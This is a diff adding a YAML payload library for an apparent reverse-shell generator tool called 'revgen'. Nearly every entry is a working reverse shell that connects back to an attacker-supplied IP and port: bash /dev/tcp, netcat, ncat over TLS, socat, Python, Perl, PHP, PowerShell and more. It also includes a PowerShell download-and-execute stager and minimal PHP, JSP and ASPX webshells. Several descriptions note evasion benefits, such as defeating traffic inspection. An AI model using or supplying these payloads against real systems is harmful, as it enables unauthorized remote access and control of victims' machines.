@@ -1,0 +1,287 @@
+# revgen payload library
+# Tokens available inside `template`: %%IP%%  %%PORT%%  %%SHELL%%
+# category: unix | windows | webshell | stager
+# no_ip_port: true  -> payload doesn't need -i/-p (webshells that take cmd as a param)
+# needs_shell: true -> template uses %%SHELL%% (defaults to /bin/sh, overridable with --shell)
+
+- id: bash-tcp
+  category: unix
+  shortcut: bash
+  desc: Classic bash /dev/tcp TCP redirection (needs bash built with /dev/tcp support)
+  ext: sh
+  template: |
+    bash -i >& /dev/tcp/%%IP%%/%%PORT%% 0>&1
+
+- id: bash-tcp-bg
+  category: unix
+  shortcut: bashbg
+  desc: Same as bash-tcp but backgrounded with setsid, survives the parent shell closing
+  ext: sh
+  template: |
+    setsid bash -c 'bash -i >& /dev/tcp/%%IP%%/%%PORT%% 0>&1' &
+
+- id: bash-udp
+  category: unix
+  shortcut: bashudp
+  desc: Bash reverse shell over UDP
+  ext: sh
+  template: |
+    bash -i >& /dev/udp/%%IP%%/%%PORT%% 0>&1
+
+- id: bash-fd
+  category: unix
+  shortcut: bashfd
+  desc: File-descriptor trick variant, avoids the literal string "-i" in the command line
+  ext: sh
+  template: |
+    exec 5<>/dev/tcp/%%IP%%/%%PORT%%; cat <&5 | while read line; do $line 2>&5 >&5; done
+
+- id: nc-mkfifo
+  category: unix
+  shortcut: nc
+  desc: Netcat without -e, using a named pipe (works with any netcat build)
+  ext: sh
+  needs_shell: true
+  template: |
+    rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|%%SHELL%% -i 2>&1|nc %%IP%% %%PORT%% >/tmp/f
+
+- id: nc-e
+  category: unix
+  shortcut: nce
+  desc: Traditional netcat / busybox nc with -e (GAPING_SECURITY_HOLE build)
+  ext: sh
+  needs_shell: true
+  template: |
+    nc -e %%SHELL%% %%IP%% %%PORT%%
+
+- id: nc-c
+  category: unix
+  shortcut: ncc
+  desc: OpenBSD netcat -c variant
+  ext: sh
+  needs_shell: true
+  template: |
+    nc -c %%SHELL%% %%IP%% %%PORT%%
+
+- id: ncat-e
+  category: unix
+  shortcut: ncat
+  desc: Ncat (nmap project) with -e
+  ext: sh
+  needs_shell: true
+  template: |
+    ncat %%IP%% %%PORT%% -e %%SHELL%%
+
+- id: ncat-ssl
+  category: unix
+  shortcut: ncatssl
+  desc: Ncat over TLS, defeats plaintext traffic inspection (listener needs --ssl too)
+  ext: sh
+  needs_shell: true
+  template: |
+    ncat --ssl %%IP%% %%PORT%% -e %%SHELL%%
+
+- id: socat-tty
+  category: unix
+  shortcut: socat
+  desc: Socat full TTY shell (best interactivity, job control, Ctrl-C works). Listener needs socat too
+  ext: sh
+  template: |
+    socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:%%IP%%:%%PORT%%
+
+- id: python2
+  category: unix
+  shortcut: py2
+  desc: Python 2 socket/subprocess reverse shell
+  ext: py
+  needs_shell: true
+  template: |
+    python2 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("%%IP%%",%%PORT%%));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);p=subprocess.call(["%%SHELL%%","-i"]);'
+
+- id: python3
+  category: unix
+  shortcut: py
+  desc: Python 3 socket/pty reverse shell
+  ext: py
+  needs_shell: true
+  template: |
+    python3 -c 'import socket,subprocess,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("%%IP%%",%%PORT%%));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("%%SHELL%%")'
+
+- id: perl
+  category: unix
+  shortcut: perl
+  desc: Classic pentestmonkey Perl reverse shell
+  ext: pl
+  needs_shell: true
+  template: |
+    perl -e 'use Socket;$i="%%IP%%";$p=%%PORT%%;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("%%SHELL%% -i");};'
+
+- id: perl-nosh
+  category: unix
+  shortcut: perlalt
+  desc: Perl variant that avoids calling exec on a shell path directly (IO::Socket + fork)
+  ext: pl
+  template: |
+    perl -MIO -e '$c=new IO::Socket::INET(PeerAddr,"%%IP%%:%%PORT%%");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;'
+
+- id: ruby
+  category: unix
+  shortcut: ruby
+  desc: Ruby TCPSocket reverse shell
+  ext: rb
+  needs_shell: true
+  template: |
+    ruby -rsocket -e'f=TCPSocket.open("%%IP%%",%%PORT%%).to_i;exec sprintf("%%SHELL%% -i <&%d >&%d 2>&%d",f,f,f)'
+
+- id: php-exec
+  category: unix
+  shortcut: php
+  desc: PHP fsockopen + exec (pentestmonkey-style)
+  ext: php
+  needs_shell: true
+  template: |
+    php -r '$sock=fsockopen("%%IP%%",%%PORT%%);exec("%%SHELL%% -i <&3 >&3 2>&3");'
+
+- id: php-shellexec
+  category: unix
+  shortcut: phpse
+  desc: PHP fsockopen + shell_exec
+  ext: php
+  needs_shell: true
+  template: |
+    php -r '$sock=fsockopen("%%IP%%",%%PORT%%);shell_exec("%%SHELL%% -i <&3 >&3 2>&3");'
+
+- id: php-procopen
+  category: unix
+  shortcut: phppo
+  desc: PHP fsockopen + proc_open (keeps stdio wired through pipes explicitly)
+  ext: php
+  needs_shell: true
+  template: |
+    php -r '$sock=fsockopen("%%IP%%",%%PORT%%);$proc=proc_open("%%SHELL%% -i", array(0=>$sock,1=>$sock,2=>$sock),$pipes);'
+
+- id: awk
+  category: unix
+  shortcut: awk
+  desc: Gawk /inet reverse shell (needs gawk compiled with TCP/IP support)
+  ext: awk
+  template: |
+    awk 'BEGIN{s="/inet/tcp/0/%%IP%%/%%PORT%%";for(;s|&getline c;close(c))while((c|getline)>0)print|&s;close(s)}' /dev/null
+
+- id: golang
+  category: unix
+  shortcut: go
+  desc: Go reverse shell, compiled and run on the fly with `go run`
+  ext: go
+  template: |
+    echo 'package main;import("os/exec";"net");func main(){c,_:=net.Dial("tcp","%%IP%%:%%PORT%%");cmd:=exec.Command("/bin/sh");cmd.Stdin=c;cmd.Stdout=c;cmd.Stderr=c;cmd.Run()}' > /tmp/rg.go && go run /tmp/rg.go
+
+- id: lua
+  category: unix
+  shortcut: lua
+  desc: Lua reverse shell (needs luasocket)
+  ext: lua
+  template: |
+    lua -e "require('socket');require('os');t=socket.tcp();t:connect('%%IP%%','%%PORT%%');while true do local cmd,status=t:receive();local f=io.popen(cmd,'r');local s=f:read('*a');f:close();t:send(s);if status=='closed' then break end end"
+
+- id: java
+  category: unix
+  shortcut: java
+  desc: Java reverse shell via jrunscript, piping a bash process through a socket
+  ext: java
+  template: |
+    jrunscript -e "s=new java.net.Socket('%%IP%%',%%PORT%%);po=s.getOutputStream();pi=s.getInputStream();OS=Runtime.getRuntime().exec('/bin/bash');po1=OS.getOutputStream();pi1=OS.getInputStream();pi2=OS.getErrorStream();while(!s.isClosed()){while(pi.available()>0)po1.write(pi.read());while(pi1.available()>0)po.write(pi1.read());while(pi2.available()>0)po.write(pi2.read());po.flush();po1.flush();Thread.sleep(50);try{exitValue=OS.exitValue();break;}catch (e){}};"
+
+- id: telnet
+  category: unix
+  shortcut: telnet
+  desc: Two-way telnet shell via a named pipe (for boxes with no nc/python/perl)
+  ext: sh
+  needs_shell: true
+  template: |
+    rm -f /tmp/p;mknod /tmp/p p;telnet %%IP%% %%PORT%% 0</tmp/p | %%SHELL%% 1>/tmp/p
+
+- id: nodejs
+  category: unix
+  shortcut: node
+  desc: Node.js reverse shell, pipes a spawned shell's stdio through a TCP socket
+  ext: js
+  template: |
+    (function(){var net=require("net"),cp=require("child_process"),sh=cp.spawn("/bin/sh",[]);var client=new net.Socket();client.connect(%%PORT%%,"%%IP%%",function(){client.pipe(sh.stdin);sh.stdout.pipe(client);sh.stderr.pipe(client);});return /a/;})();
+
+- id: powershell-tcp
+  category: windows
+  shortcut: ps
+  desc: Nishang-style interactive PowerShell TCP reverse shell (Invoke-PowerShellTcp condensed)
+  ext: ps1
+  template: |
+    powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('%%IP%%',%%PORT%%);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+
+- id: powershell-stager
+  category: windows
+  shortcut: psweb
+  desc: Downloads and runs a remote .ps1 via IEX (host shell.ps1 yourself, e.g. python3 -m http.server PORT)
+  ext: ps1
+  template: |
+    powershell -nop -w hidden -c "IEX (New-Object Net.WebClient).DownloadString('http://%%IP%%:%%PORT%%/shell.ps1')"
+
+- id: nc-windows
+  category: windows
+  shortcut: ncwin
+  desc: nc.exe with -e cmd.exe (needs nc.exe present/uploaded on the target)
+  ext: bat
+  template: |
+    nc.exe -e cmd.exe %%IP%% %%PORT%%
+
+- id: python-windows
+  category: windows
+  shortcut: pywin
+  desc: Python reverse shell that spawns cmd.exe instead of /bin/sh (for Windows hosts with Python)
+  ext: py
+  template: |
+    python3 -c "import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(('%%IP%%',%%PORT%%));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);p=subprocess.call(['cmd.exe'])"
+
+- id: php-windows
+  category: windows
+  shortcut: phpwin
+  desc: PHP webshell on a Windows host, shells out to nc.exe (upload nc.exe alongside it)
+  ext: php
+  no_ip_port: false
+  template: |
+    <?php echo shell_exec("nc.exe -e cmd.exe %%IP%% %%PORT%%"); ?>
+
+- id: php-webshell
+  category: webshell
+  shortcut: phpws
+  desc: Minimal PHP command-exec webshell, not a reverse shell by itself — browse to it with ?cmd=
+  ext: php
+  no_ip_port: true
+  template: |
+    <?php system($_GET['cmd']); ?>
+
+- id: php-webshell-passthru
+  category: webshell
+  shortcut: phpwsp
+  desc: Same as php-webshell but streams raw output with passthru (better for binaries)
+  ext: php
+  no_ip_port: true
+  template: |
+    <?php passthru($_GET['cmd']); ?>
+
+- id: jsp-webshell
+  category: webshell
+  shortcut: jspws
+  desc: Minimal JSP command-exec webshell (?cmd=)
+  ext: jsp
+  no_ip_port: true
+  template: |
+    <% Runtime.getRuntime().exec(request.getParameter("cmd")); %>
+
+- id: aspx-webshell
+  category: webshell
+  shortcut: aspxws
+  desc: Minimal ASPX command-exec webshell (?cmd=)
+  ext: aspx
+  no_ip_port: true
+  template: |
+    <%@ Page Language="C#" %><% System.Diagnostics.Process.Start("cmd.exe", "/c " + Request["cmd"]); %>
